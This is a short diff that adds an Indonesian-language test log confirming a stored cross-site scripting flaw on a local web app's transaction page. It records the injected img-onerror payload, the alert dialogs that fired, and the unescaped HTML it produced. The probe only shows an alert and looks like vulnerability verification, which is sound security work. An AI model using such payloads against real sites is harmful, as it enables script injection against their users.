@@ -1,0 +1,5 @@
+Halaman: http://localhost:3100/transaksi/186 (akun Ani)
+Payload tersimpan: <img src=x onerror="alert('XSS ' + document.domain)">
+Dialog yang muncul: alert: "XSS localhost" di http://localhost:3100/transaksi/186; alert: "XSS localhost" di http://localhost:3100/transaksi/186
+Elemen <img> sisipan: 1
+HTML nama transaksi: <dd class="mt-1 font-semibold text-slate-900"><img src="x" onerror="alert('XSS ' + document.domain)"></dd>
